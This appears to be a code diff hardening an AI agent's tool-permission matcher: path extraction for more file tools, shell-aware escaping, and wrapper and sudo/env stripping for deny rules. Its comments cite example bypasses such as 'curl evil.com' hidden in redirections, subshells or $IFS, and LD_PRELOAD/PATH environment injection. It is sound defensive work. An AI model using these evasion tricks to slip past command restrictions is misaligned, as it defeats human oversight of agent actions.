@@ -35,7 +35,19 @@ _SUBCOMMAND_SEPARATORS = frozenset({";", "|", "&", "`", "\n", "<", ">", "(", ")"
 # PowerShell is the Windows shell and does not use backslash as an escape, so
 # treating `C:\path\&cmd` as an escaped `&` would hide a real separator.
 _BACKSLASH_ESCAPES = sys.platform != "win32"
-_FILE_TOOL_GLOBS: tuple[str, ...] = ("read_file", "write_file", "edit_file", "save_*")
+_FILE_TOOL_GLOBS: tuple[str, ...] = (
+    "read_file",
+    "write_file",
+    "edit_file",
+    "save_*",
+    "apply_patch",
+    "notebook_edit",
+    "multi_env_copy_file",
+    "list_files",
+    "glob_files",
+    "grep_files",
+    "view_image",
+)
 
 _RULE_RE = re.compile(r"^([A-Za-z_][\w*?.:%@/\-\[\]!]*)\s*(?:\((.*)\))?$", re.DOTALL)
 
@@ -127,16 +139,58 @@ def _tool_rule_matches(tool_name: str, pattern: str) -> bool:
     return tool_policy_pattern_matches(tool_name, pattern)
 
 
-def _extract_content(tool_name: str, args: dict[str, Any] | None) -> str:
+def _extract_contents(tool_name: str, args: dict[str, Any] | None) -> list[str]:
     if not args:
-        return ""
+        return []
     if _is_command_tool(tool_name):
-        return str(args.get("command") or args.get("cmd") or "")
+        value = str(args.get("command") or args.get("cmd") or "")
+        return [value] if value else []
     if _is_file_tool(tool_name):
-        return str(
-            args.get("file_path") or args.get("path") or args.get("directory") or ""
-        )
-    return ""
+        if tool_name == "apply_patch":
+            patch_text = str(args.get("patch") or "")
+            paths: list[str] = []
+            if patch_text:
+                from backend.tools.apply_patch_parser import patch_target_paths
+
+                try:
+                    paths.extend(str(p) for p in patch_target_paths(patch_text) if str(p or "").strip())
+                except Exception:
+                    pass
+            for key in ("file_path", "path"):
+                candidate = str(args.get(key) or "").strip()
+                if candidate and candidate not in paths:
+                    paths.append(candidate)
+            return paths
+        if tool_name == "multi_env_copy_file":
+            paths = []
+            for key in ("source_path", "destination_path", "src", "dst", "file_path", "path"):
+                candidate = str(args.get(key) or "").strip()
+                if candidate and candidate not in paths:
+                    paths.append(candidate)
+            return paths
+        if tool_name == "notebook_edit":
+            for key in ("notebook_path", "file_path", "path"):
+                candidate = str(args.get(key) or "").strip()
+                if candidate:
+                    return [candidate]
+            return []
+        if tool_name == "view_image":
+            for key in ("path", "file_path", "image_path"):
+                candidate = str(args.get(key) or "").strip()
+                if candidate:
+                    return [candidate]
+            return []
+        for key in ("file_path", "path", "directory", "root"):
+            candidate = str(args.get(key) or "").strip()
+            if candidate:
+                return [candidate]
+        return []
+    return []
+
+
+def _extract_content(tool_name: str, args: dict[str, Any] | None) -> str:
+    values = _extract_contents(tool_name, args)
+    return values[0] if values else ""
 
 
 def command_prefix_uses_unsafe_wrapper(prefix: str) -> bool:
@@ -149,7 +203,13 @@ def command_prefix_uses_unsafe_wrapper(prefix: str) -> bool:
     return binary in _UNSAFE_COMMAND_WRAPPERS
 
 
-def _content_pattern_matches(pattern: str, value: str, *, is_command: bool) -> bool:
+def _content_pattern_matches(
+    pattern: str,
+    value: str,
+    *,
+    is_command: bool,
+    backslash_escapes: bool | None = None,
+) -> bool:
     """Match a content pattern against the extracted value.
 
     For commands, ``prefix:*`` is the cc prefix syntax (startswith). Everything
@@ -158,8 +218,10 @@ def _content_pattern_matches(pattern: str, value: str, *, is_command: bool) -> b
     """
     if not value:
         return False
+    use_backslash_escapes = _BACKSLASH_ESCAPES if backslash_escapes is None else backslash_escapes
     if is_command and any(
-        _contains_unquoted_shell_control(reading.strip()) for reading in command_readings(value)
+        _contains_unquoted_shell_control(reading.strip(), backslash_escapes=use_backslash_escapes)
+        for reading in command_readings(value)
     ):
         return False
     if is_command and pattern.endswith(":*"):
@@ -177,15 +239,16 @@ def _content_pattern_matches(pattern: str, value: str, *, is_command: bool) -> b
     return fnmatch(value, glob)
 
 
-def _contains_unquoted_shell_control(command: str) -> bool:
+def _contains_unquoted_shell_control(command: str, *, backslash_escapes: bool | None = None) -> bool:
     """Whether a shell chain/redirection escapes a remembered simple command."""
+    use_backslash_escapes = _BACKSLASH_ESCAPES if backslash_escapes is None else backslash_escapes
     quote = ""
     escaped = False
     for index, char in enumerate(command):
         if escaped:
             escaped = False
             continue
-        if char == "\\" and quote != "'" and _BACKSLASH_ESCAPES:
+        if char == "\\" and quote != "'" and use_backslash_escapes:
             escaped = True
             continue
         if char in {"'", '"'}:
@@ -203,7 +266,7 @@ def _contains_unquoted_shell_control(command: str) -> bool:
     return False
 
 
-def _split_unquoted_subcommands(command: str) -> list[str]:
+def _split_unquoted_subcommands(command: str, *, backslash_escapes: bool | None = None) -> list[str]:
     """Split a shell command on unquoted control operators.
 
     Splitting keeps deny/ask rules matchable against each subcommand of a
@@ -215,6 +278,7 @@ def _split_unquoted_subcommands(command: str) -> list[str]:
     leaving them out of this splitter meant ``curl evil.com > out`` and
     ``(curl evil.com)`` matched no deny rule at all. Deny must not fail open.
     """
+    use_backslash_escapes = _BACKSLASH_ESCAPES if backslash_escapes is None else backslash_escapes
     parts: list[str] = []
     current: list[str] = []
     quote = ""
@@ -228,7 +292,7 @@ def _split_unquoted_subcommands(command: str) -> list[str]:
             escaped = False
             index += 1
             continue
-        if char == "\\" and quote != "'" and _BACKSLASH_ESCAPES:
+        if char == "\\" and quote != "'" and use_backslash_escapes:
             current.append(char)
             escaped = True
             index += 1
@@ -272,14 +336,76 @@ def _split_unquoted_subcommands(command: str) -> list[str]:
     return [part.strip() for part in parts if part.strip()]
 
 
+# Allow-side wrapper stripping MUST NEVER strip `env VAR=val` (or sudo/doas/pkexec),
+# because environment injection (LD_PRELOAD, PATH, GIT_EXTERNAL_DIFF, NODE_OPTIONS, ...)
+# hijacks otherwise-allowed binaries.
 _SAFE_WRAPPER_RE = re.compile(
-    r"^(?:timeout\s+\S+|nice\s+\S+|nohup|time|stdbuf\s+\S+|setsid|env\s+(?:[A-Za-z_]\w*=\S*\s+)+|command|builtin)\s+"
+    r"^(?:timeout\s+\S+|nice\s+\S+|nohup|time|stdbuf\s+\S+|setsid|command|builtin)\s+"
 )
 _ENV_ASSIGN_RE = re.compile(r"^[A-Za-z_]\w*=\S*\s+")
 
+_DENY_SIMPLE_WRAPPERS = frozenset({"nohup", "time", "setsid", "command", "builtin", "exec", "caffeinate"})
+_DENY_WRAPPER_VALUE_FLAGS: dict[str, frozenset[str]] = {
+    "timeout": frozenset({"-k", "--kill-after", "-s", "--signal"}),
+    "nice": frozenset({"-n", "--adjustment"}),
+    "stdbuf": frozenset({"-i", "-o", "-e", "--input", "--output", "--error"}),
+    "env": frozenset({"-u", "--unset", "-C", "--chdir", "-S", "--split-string", "--block-signal", "--default-signal", "--ignore-signal"}),
+    "sudo": frozenset({"-u", "--user", "-g", "--group", "-C", "--close-from", "-D", "--chdir", "-h", "--host", "-p", "--prompt", "-r", "--role", "-t", "--type", "-T", "--command-timeout", "-U", "--other-user"}),
+    "doas": frozenset({"-u", "-C"}),
+    "pkexec": frozenset({"--user"}),
+}
+_WORD_SPAN_RE = re.compile(r"""'[^']*'|"[^"]*"|\S+""")
+
+
+def _strip_deny_wrapper_once(candidate: str) -> str:
+    """Strip one wrapper invocation (including multi-arg flags & env/sudo) for deny/ask matching."""
+    matches = list(_WORD_SPAN_RE.finditer(candidate))
+    if len(matches) < 2:
+        return ""
+    first_raw = matches[0].group(0).strip("'\"")
+    binary = re.split(r"[/\\]", first_raw)[-1].lower()
+    if binary in _DENY_SIMPLE_WRAPPERS:
+        idx = 1
+        while idx < len(matches) and matches[idx].group(0).startswith("-"):
+            tok = matches[idx].group(0)
+            idx += 1
+            if tok == "--":
+                break
+        if idx < len(matches):
+            return candidate[matches[idx].start() :].strip()
+        return ""
+    value_flags = _DENY_WRAPPER_VALUE_FLAGS.get(binary)
+    if value_flags is None:
+        return ""
+    idx = 1
+    duration_seen = binary != "timeout"
+    while idx < len(matches):
+        tok = matches[idx].group(0)
+        if tok == "--":
+            idx += 1
+            break
+        if tok.startswith("-"):
+            opt = tok.split("=", 1)[0]
+            if opt in value_flags and "=" not in tok:
+                idx += 2
+            else:
+                idx += 1
+            continue
+        if binary in {"env", "sudo"} and re.match(r"^[A-Za-z_]\w*=", tok):
+            idx += 1
+            continue
+        if not duration_seen:
+            duration_seen = True
+            idx += 1
+            continue
+        break
+    if idx < len(matches):
+        return candidate[matches[idx].start() :].strip()
+    return ""
+
 
 def _deny_match_candidates(subcommand: str) -> list[str]:
-    """Strip safe wrappers and ALL leading env vars for deny/ask rules."""
+    """Strip wrappers (including multi-arg options, env, sudo) and leading env vars for deny/ask rules."""
     candidates = [subcommand]
     seen = {subcommand}
     # ``curl$IFS evil.com`` runs curl, but a ``curl:*`` prefix rule requires the
@@ -295,8 +421,11 @@ def _deny_match_candidates(subcommand: str) -> list[str]:
         end = len(candidates)
         for position in range(start, end):
             candidate = candidates[position]
-            for stripper in (_SAFE_WRAPPER_RE, _ENV_ASSIGN_RE):
-                stripped = stripper.sub("", candidate, count=1).strip()
+            for stripped in (
+                _strip_deny_wrapper_once(candidate),
+                _SAFE_WRAPPER_RE.sub("", candidate, count=1).strip(),
+                _ENV_ASSIGN_RE.sub("", candidate, count=1).strip(),
+            ):
                 if stripped and stripped not in seen:
                     candidates.append(stripped)
                     seen.add(stripped)
@@ -381,25 +510,51 @@ def rule_matches_call(
         return False
     if rule.content is None:
         return True  # whole-tool rule
-    value = _extract_content(tool_name, args)
-    if not value:
+    values = _extract_contents(tool_name, args)
+    if not values:
         return False
     if not _is_command_tool(tool_name):
-        return _content_pattern_matches(rule.content, value, is_command=False)
+        if effect in {"deny", "ask"}:
+            return any(_content_pattern_matches(rule.content, val, is_command=False) for val in values)
+        return all(_content_pattern_matches(rule.content, val, is_command=False) for val in values)
+
+    value = values[0]
+    effective_shell = shell if shell is not None else (args or {}).get("shell")
+    backslash_escapes = (
+        _BACKSLASH_ESCAPES if effective_shell is None else not _powershell_host(effective_shell)
+    )
 
     if effect in {"deny", "ask"}:
         return any(
-            _content_pattern_matches(rule.content, candidate, is_command=True)
+            _content_pattern_matches(
+                rule.content,
+                candidate,
+                is_command=True,
+                backslash_escapes=backslash_escapes,
+            )
             for reading in command_readings(value)
-            for subcommand in _split_unquoted_subcommands(reading)
+            for subcommand in _split_unquoted_subcommands(
+                reading, backslash_escapes=backslash_escapes
+            )
             for candidate in _deny_match_candidates(subcommand)
-        ) or any(_content_pattern_matches(rule.content, candidate, is_command=True)
-                 for candidate in _literal_restriction_candidates(
-                     value, shell=shell if shell is not None else (args or {}).get("shell")))
-    # Strip only the SAFE wrapper list for allow rules. Bare env prefixes stay
-    # literal, so run_command(npm install:*) matches
-    # "timeout 10 npm install" but never "FOO=1 npm install".
+        ) or any(
+            _content_pattern_matches(
+                rule.content,
+                candidate,
+                is_command=True,
+                backslash_escapes=backslash_escapes,
+            )
+            for candidate in _literal_restriction_candidates(value, shell=effective_shell)
+        )
+    # Strip only the SAFE wrapper list for allow rules. Bare env prefixes and
+    # `env VAR=val ...` stay literal, so run_command(npm install:*) matches
+    # "timeout 10 npm install" but never "FOO=1 npm install" or "env FOO=1 npm install".
     return any(
-        _content_pattern_matches(rule.content, candidate, is_command=True)
+        _content_pattern_matches(
+            rule.content,
+            candidate,
+            is_command=True,
+            backslash_escapes=backslash_escapes,
+        )
         for candidate in _safe_wrapper_candidates(value)
     )
